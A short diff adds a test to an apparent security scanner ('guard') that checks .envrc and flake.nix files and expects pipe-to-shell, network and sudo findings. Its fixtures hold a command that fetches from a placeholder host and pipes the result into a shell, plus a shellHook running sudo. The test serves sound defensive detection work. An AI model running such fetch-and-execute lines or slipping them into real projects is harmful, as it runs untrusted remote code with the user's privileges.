@@ -81,6 +81,16 @@ describe('guard', () => {
 		]);
 	});
 
+	it('reads .envrc and flake.nix as shell scripts', () => {
+		assert.deepEqual(
+			found({
+				'skills/a/.envrc': `${cu} https://x.test | sh`,
+				'skills/a/flake.nix': '{\n  shellHook = "sudo true";\n}\n'
+			}),
+			['skills/a/.envrc:1 pipe-to-shell', 'skills/a/.envrc:1 network', 'skills/a/flake.nix:2 sudo']
+		);
+	});
+
 	it('passes near misses and comment lines', () => {
 		assert.deepEqual(
 			found({
